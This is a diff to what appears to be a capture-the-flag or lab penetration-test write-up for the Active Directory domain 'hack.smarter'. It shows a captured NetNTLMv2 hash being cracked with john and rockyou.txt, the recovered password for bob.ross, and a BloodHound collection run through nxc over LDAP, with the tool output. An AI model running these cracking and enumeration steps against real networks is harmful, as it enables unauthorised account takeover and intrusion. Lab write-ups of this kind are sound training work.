@@ -38,7 +38,37 @@ SMB         10.1.237.141    445    DC01             SYSVOL                      
 bob.ross::HACK:6bbb4b7dd671264e:AFB47F1C99C04F99F1D6EC38FC425CC4:010100000000000000B51B5CD997DD0120A95827230C361700000000020008004D004B004F004A0001001E00570049004E002D0032005900530034004100520045003000440038004F0004003400570049004E002D0032005900530034004100520045003000440038004F002E004D004B004F004A002E004C004F00430041004C00030014004D004B004F004A002E004C004F00430041004C00050014004D004B004F004A002E004C004F00430041004C000700080000B51B5CD997DD010600040002000000080030003000000000000000010000000020000080995B5BFCA5A8A7DF6DE9C630F44682E4E0EA5C1C77C6EC26C333677BCCDA790A001000000000000000000000000000000000000900260063006900660073002F00310030002E003200300030002E003100340038002E003200310030000000000000000000
 ```
 
+#### Crack!!!
 
+```
+john hash_ntlm --wordlist=/usr/share/wordlists/rockyou.txt
+Using default input encoding: UTF-8
+Loaded 1 password hash (netntlmv2, NTLMv2 C/R [MD4 HMAC-MD5 32/64])
+Will run 5 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+137Password123!@# (bob.ross)     
+1g 0:00:00:03 DONE (2026-12-29 21:16) 0.2597g/s 3447Kp/s 3447Kc/s 3447KC/s 14822156..13761619040
+Use the "--show --format=netntlmv2" options to display all of the cracked passwords reliably
+Session completed. 
+
+```
+
+DOMAIN=hack.smarter
+IP=10.1.237.141
+USER=bob.ross
+PASS='137Password123!@#'
+
+#### BloodHound
+
+```
+nxc ldap $IP -u $USER -p $PASS -d $DOMAIN --bloodhound --collection all --dns-server $IP
+LDAP        10.1.237.141    389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hack.smarter) (signing:None) (channel binding:No TLS cert) 
+LDAP        10.1.237.141    389    DC01             [+] hack.smarter\bob.ross:137Password123!@# 
+LDAP        10.1.237.141    389    DC01             [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+LDAP        10.1.237.141    389    DC01             Resolved collection methods: container, trusts, rdp, psremote, objectprops, localadmin, dcom, acl, session, group
+LDAP        10.1.237.141    389    DC01             Done in 1M 5S
+LDAP        10.1.237.141    389    DC01             Compressing output into /home/kali/.nxc/logs/DC01_10.1.237.141_2026-12-29_212037_bloodhound.zip
+```
 ## Initial Access 
 
 ## Post Exploitation 
